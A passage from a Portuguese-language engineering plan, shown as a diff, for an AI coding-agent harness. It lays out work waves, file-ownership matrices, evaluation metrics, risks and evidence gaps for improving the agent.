+| W3-T3 hooks | Q19 (registry/loader) | `src/hooks/registry.ts`, `src/hooks/loader.ts`; `test/hooks/*` |
+| W3-T4 ops/tools | Q20 (sinal e deadline) | `src/operations/*.ts`, `src/tools/registry.ts`, `src/tools/shell.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`; `test/operations/*`, `test/tools/*` |
+| W3-T5 workflow | Q21 → Q22 → Q23 | `src/validation/gates.ts`, `src/workflows/implement.ts`, `src/workflows/runner.ts`, `src/orchestrator/machine.ts`, `src/orchestrator/handoff.ts` (novo); `test/validation/*`, `test/workflows/*`, `test/orchestrator/*` |
+
+**Critério de saída da onda 3:** A×B contra o baseline (k=3) sem regressão de pass@1
+fora do ruído; custo por tarefa resolvida reportado; `halted_no_progress` +
+`repetition_limit` + `time_limit` aparecem com `failureClass` correto nos testes;
+`bun run check` verde.
+
+### Onda 4 — durável e P2 condicionados
+
+| Trilha | Itens | Arquivos exclusivos |
+|---|---|---|
+| W4-T1 **dona do loop** + fs | Q27 → Q26 (checagem; cascata só com dado) → Q29 (só com dado) → Q33 (só com dado) | `src/kernel/loop.ts`, `src/tools/fs.ts`; `test/kernel/loop.test.ts`, `test/tools/fs.test.ts` |
+| W4-T2 permissões | Q28 (shell/registry) | `src/tools/shell.ts`, `src/tools/registry.ts`; `test/tools/{shell,registry}.test.ts` |
+| W4-T3 durável | Q24 → Q25 → Q28 (flag `--unsafe-yolo`, → depois de W4-T2) | `src/orchestrator/machine.ts`, `src/workflows/runner.ts`, `src/kernel/snapshot.ts` (novo), `src/cli.ts`; `test/workflows/*`, `test/kernel/snapshot.test.ts`, `test/cli.test.ts` |
+| W4-T4 isolamento | Q30 | `src/tools/team.ts`, `src/operations/worktree.ts` (novo); `test/tools/team.test.ts` |
+| W4-T5 backend | Q31 (após decisão do operador) | `src/config.ts`, `src/cli-commands/init.ts`; `test/config.test.ts`, `test/cli-commands/init.test.ts` |
+| W4-T6 hooks do projeto | Q32 | `.ai/hooks/*`, `package.json`, `biome.json`; `test/hooks/security-monitor.test.ts` (novo) |
+
+**Critério de saída da onda 4:** Q24.1–Q24.3 verdes; um run real abortado na
+IMPLEMENT é retomado e concluído; itens condicionados (Q26 cascata, Q29, Q33) têm no
+PR o relatório A×B que os justifica ou são registrados como "não entra" com o
+número; `bun run check` verde.
+
+### Onda 5 — backlog P3
+
+| Trilha | Itens | Arquivos exclusivos |
+|---|---|---|
+| W5-T1 | Q34 | `src/tools/subagent.ts`, `src/tools/team.ts`, `src/subagents/profiles.ts` |
+| W5-T2 | Q35 | `src/kernel/compaction.ts` |
+| W5-T3 | Q37 → Q36 (só com gatilho §11) | `src/config.ts`, `src/orchestrator/machine.ts`, `src/workflows/implement.ts` |
+| W5-T4 | Q38 (sozinho: G e fronteira de segurança) | `src/operations/jail.ts`, `src/workers/runner.ts` |
+| W5-T5 | Q39 | `src/cli-commands/stats.ts` |
+
+**Critério de saída da onda 5:** cada item com seus critérios verdes ou adiado com
+gatilho registrado; nenhum regride a suíte.
+
+### 7.1 Matriz trilha × arquivo (fontes compartilhadas entre ondas)
+
+Só arquivos que aparecem em mais de uma trilha **em ondas diferentes**; em cada linha,
+no máximo uma trilha por onda.
+
+| Arquivo | Onda 1 | Onda 2 | Onda 3 | Onda 4 | Onda 5 |
+|---|---|---|---|---|---|
+| `src/kernel/loop.ts` | T1 | — | T1 | T1 | — |
+| `src/tools/registry.ts` | T1 | — | T4 | T2 | — |
+| `src/tools/shell.ts` | T3 | — | T4 | T2 | — |
+| `src/kernel/llm.ts` | T4 | T2 | T2 | — | — |
+| `src/kernel/budget.ts` | T4 | T2 | — | — | — |
+| `src/orchestrator/machine.ts` | T2 | T3 | T5 | T3 | T3 |
+| `src/workflows/implement.ts` | T2 | — | T5 | — | T3 |
+| `src/workflows/runner.ts` | T2 | — | T5 | T3 | — |
+| `src/cli.ts` | T4 | T3 | — | T3 | — |
+| `src/config.ts` | — | T3 | — | T5 | T3 |
+| `src/tools/team.ts` | — | T4 | T4 | T4 | T1 |
+| `src/tools/subagent.ts` | — | T4 | T4 | — | T1 |
+| `src/hooks/registry.ts` | — | T4 | T3 | — | — |
+| `src/operations/jail.ts` | T3 | — | T4 | — | T4 |
+| `src/workers/runner.ts` | T5 | — | — | — | T4 |
+| `src/subagents/profiles.ts` | — | — | T1 | — | T1 |
+
+## 8. Medição
+
+A suíte da Q11 é o instrumento das ondas 3–5. Regras:
+
+1. **Tarefas:** as 5 salas da demo `os-study-planner` (01 Visão geral, 02, 03, 04,
+   05 Simulados), cada uma com `task.md` no formato TAREFA.md, `repo@sha` fixo
+   (anterior ao alinhamento já mesclado) e `check.sh` que falha nesse sha.
+2. **Baseline:** `docs/evals/baseline-<sha-do-hx>.json`, k=3, gerado ao fim da onda 2
+   com o hx da onda 2. Toda comparação posterior roda as mesmas tarefas e modelos.
+3. **Métricas por tarefa:** pass@1, pass^3, `usdEquivalent`, custo por tarefa
+   resolvida, tokens não cacheados, `cacheHitRate`, iterações por fase, `wall_s`,
+   `failureClass`, taxa de `edit_file` ERRO e `run_command` BLOQUEADO.
+4. **Exclusões:** tentativas `provider`/`config` saem do denominador e são reportadas
+   à parte; se > 1/3 das tentativas, a comparação é inválida.
+5. **Decisão:** diferença dentro do intervalo bootstrap = "dentro do ruído" (não
+   prova ganho nem perda). Regressão = pass@1 cai > 1 tarefa ou USD sobe > 25%.
+
+| Onda | Hipótese medida | Métrica decisiva |
+|---|---|---|
+| 1 (pré-baseline) | Desfechos honestos | Nº de tentativas com `outcome = completed` e oráculo falhando → deve ser 0 |
+| 3 | Q16/Q18/Q20 não pioram; Q22/Q23 reduzem custo | pass@1 sem regressão; iterações do CORRECT e do reviewer; USD/tarefa resolvida |
+| 3 | Q12 + Q18 não quebram cache | `cacheHitRate` não cai |
+| 4 | Q26 cascata, Q28 escalonamento, Q29, Q33 só entram com dado | Q11.6 (ERRO ≥ 5%, BLOQUEADO frequente), tokens/tarefa, `wall_s` |
+| 5 | Q35/Q36 | só com compactação disparando ou gatilho §11 |
+
+## 9. Riscos
+
+| Risco | Mitigação |
+|---|---|
+| CLIProxy sem auth impede o critério de saída real da onda 1 e a Q11 | e2e com LLM falso fecha a onda 1; a onda 2 exige proxy (registrado no HANDOFF como operação do operador) |
+| Q01/Q03 cortam runs que antes "passavam" | É o objetivo; Q11 mede |
+| Q04 quebra comandos usados pelos perfis | Tabela de casos com os comandos dos runs reais; mensagem diz a parte bloqueada |
+| Preço de catálogo desatualizado | Data na tabela + override por config + `usdKnown` |
+| Conflitos de merge entre trilhas | Matriz §7.1; dependências "→ depois de" explícitas |
+| Custo da suíte | 5 tarefas, k=3, sem paralelismo; custo reportado por rodada |
+
+## 10. Critérios de aceite da spec
+
+| ID | Critério | Como se verifica |
+|---|---|---|
+| S1 | H01–H30 e as 18 melhorias da revisão cética mapeadas | §5.1 e §5.2 |
+| S2 | Cada item incluído tem evidência arquivo:linha e critérios com "Como se verifica" | §6 |
+| S3 | Trilhas de uma mesma onda com arquivos disjuntos | §7 e §7.1 |
+| S4 | `bun run check` verde (só docs mudam) | comando |
+
+## 11. Lacunas de evidência e gatilhos
+
+| # | Lacuna | Gatilho / experimento que fecha |
+|---|---|---|
+| L1 | Placares TB 2.1 e "Codex usa 3–4× menos tokens" só em agregadores | Não fechar no hx: nenhum item depende deles. Reabrir só se um dossiê confirmar na fonte primária |
+| L2 | Estudo B1 do Copilot sem números por par | Idem L1 |
+| L3 | Cursor, Claude Code, Devin, Antigravity: núcleo fechado ou só doc | Nenhum item depende só deles; reabrir se um padrão for copiado com base só neles |
+| L4 | Ganhos da hashline (6,7%→68,3%) e +6,7 pp do code mode | Experimento: braço A×B na Q11 com formato alternativo, só se Q11.6 mostrar ERRO de edição ≥ 5% |
+| L5 | Variância de benchmarks de harness | Q11 com k=3 publica a própria variância |
+| L6 | CLIProxy repassa `cached_tokens`? | Q12.3: um run real com Q06 mergeado; `jq '.cachedInputTokens'` |
+| L7 | 50 de 54 diretórios de run sem `events.jsonl` | Q14.3 no os-study-planner; Q09.6 elimina a causa provável (`events.ts:21`) |
+| L8 | Taxa real de falha de `edit_file` e de BLOQUEADO (amostras 8 e 15) | Q11.6 após o baseline |
+| L9 | Efeito de exceção num gate no `report.json` | Parcialmente fechada (A10); fecha com Q08.4 + Q19.1 |
+| L10 | Semântica de custo via assinatura | **Fechada** pelo operador (D1) |
+| L11 | "?" na matriz do Júri são ausência de evidência | Sem experimento no hx; não bloqueia item |
+| L12 | Adoção dos harnesses não medida | Fora de escopo |
+| L13 | O limite de exploração (aviso 12 / corte 20) nunca disparou num run real | Q03.1 em teste + primeira rodada da Q11 com `exploration_*` contados |
+| L14 | Compactação nunca exercitada em produção (máx. 48k tokens/chamada) | Q35 só quando `compaction` aparecer em ≥ 1 run da Q11 ou do `hx stats` |
+| G1 | Gatilho de Q36 (PLAN) | Q11 mostra ≥ 2 de 5 tarefas falhando por plano errado (critérios lidos e não cobertos) com custo medido |
+| G2 | Gatilho de MCP cliente / LSP | Primeira tarefa real que exija ferramenta de terceiro / erro de navegação que `grep`+`tsc` não resolvam |
